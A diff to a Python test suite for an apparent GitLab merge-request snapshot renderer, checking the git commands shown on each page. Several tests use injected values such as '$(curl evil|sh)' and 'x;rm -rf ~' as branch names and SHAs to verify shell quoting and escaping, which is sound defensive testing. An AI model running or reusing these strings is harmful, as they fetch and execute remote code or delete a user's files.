@@ -31,7 +31,7 @@ def test_mr_page_shows_threads_with_file_and_line(snap):
     html = (snap / "mr" / "2.html").read_text()
     assert "<code>app/views.py:42</code>" in html and "open</span>" in html
     assert "Activity (1)" in html and "assigned to @bob" in html
-    assert "git diff origin/dev...origin/mr/2" in html
+    assert "git diff refs/mr-export/heads/dev...refs/mr-export/mr/2" in html
 
 
 def test_downloaded_images_are_shown_from_the_snapshot(snap):
@@ -129,7 +129,64 @@ def test_branch_names_in_git_commands_are_shell_quoted(tmp_path):
     m = mr(9, target_branch="$(curl evil|sh)")
     render(legacy(tmp_path, [m], [m]))
     html = (tmp_path / "mr" / "9.html").read_text()
-    assert "git diff &#x27;origin/$(curl evil|sh)&#x27;...origin/mr/9" in html
+    assert "git diff &#x27;refs/mr-export/heads/$(curl evil|sh)&#x27;...refs/mr-export/mr/9" in html
+
+
+def test_mr_page_shows_git_commands_that_work_without_gitlab(tmp_path):
+    m = mr(3)
+    (tmp_path / "git.json").write_text(json.dumps({"3": {"target": "no", "emergency": None,
+                                                         "emergency_branch": None}}))
+    render(legacy(tmp_path, [m], [m]))
+    html = (tmp_path / "mr" / "3.html").read_text()
+    local, gitlab = html.index("git log --oneline refs/mr-export/heads/dev..refs/mr-export/mr/3"), \
+        html.index("git fetch origin +refs/heads/dev:refs/mr-export/heads/dev "
+                   "+refs/merge-requests/3/head:refs/mr-export/mr/3")
+    assert local < gitlab                                          # the offline commands come first
+    assert "git diff refs/mr-export/heads/dev...refs/mr-export/mr/3" in html
+    assert "git switch -c mr-3 refs/mr-export/mr/3" in html
+    assert f"head <code>{'a' * 12}</code>; if <code>git rev-parse refs/mr-export/mr/3</code>" in html
+    assert "has no Git data" not in html
+
+
+def test_mr_page_says_when_the_snapshot_did_not_read_git(tmp_path):
+    m = mr(4)
+    render(legacy(tmp_path, [m], [m]))                             # no git.json
+    html = (tmp_path / "mr" / "4.html").read_text()
+    assert "This snapshot has no Git data" in html
+    assert "git switch -c mr-4 refs/mr-export/mr/4" in html
+
+
+def test_mr_page_names_the_emergency_branch(tmp_path):
+    m = mr(7)
+    (tmp_path / "git.json").write_text(json.dumps({"7": {"target": "no", "emergency": "yes",
+                                                         "emergency_branch": "notfall/dev"}}))
+    render(legacy(tmp_path, [m], [m]))
+    html = (tmp_path / "mr" / "7.html").read_text()
+    assert "git log --oneline refs/mr-export/heads/notfall/dev..refs/mr-export/mr/7" in html
+
+
+def test_mr_page_warns_when_the_target_branch_was_not_read(tmp_path):
+    m = mr(5)
+    (tmp_path / "git.json").write_text(json.dumps({"5": {"target": "unknown", "emergency": None,
+                                                         "emergency_branch": None}}))
+    render(legacy(tmp_path, [m], [m]))
+    assert "This snapshot has no Git data" in (tmp_path / "mr" / "5.html").read_text()
+
+
+def test_a_head_sha_that_is_not_hex_stays_out_of_the_commands(tmp_path):
+    m = mr(6, sha="$(curl evil|sh)")
+    render(legacy(tmp_path, [m], [m]))
+    html = (tmp_path / "mr" / "6.html").read_text()
+    assert "...$(curl" not in html and "head <code>$(curl" not in html
+
+
+def test_branch_names_in_local_git_commands_are_shell_quoted(tmp_path):
+    m = mr(8, target_branch="$(curl evil|sh)", source_branch="x;rm -rf ~")
+    render(legacy(tmp_path, [m], [m]))
+    html = (tmp_path / "mr" / "8.html").read_text()
+    assert "git diff &#x27;refs/mr-export/heads/$(curl evil|sh)&#x27;...refs/mr-export/mr/8" in html
+    assert "git switch -c mr-8 refs/mr-export/mr/8" in html
+    assert "<code>x;rm -rf ~</code>" in html                       # only named in the text, escaped
 
 
 def test_upload_links_that_are_not_images_use_the_local_copy(snap):
@@ -302,6 +359,7 @@ def test_sort_by_label_priority_then_milestone_then_updated(tmp_path):
     assert order(html) == [6, 8, 3, 2, 5, 4, 1, 7]
     assert 'data-prio="5" data-due="2026-11-19"' in html
     assert '<option value="priority">Label priority</option>' in html
+    assert '<option value="due">Milestone due date</option>' in html
 
 
 def test_without_labels_json_top_labels_decide(tmp_path):
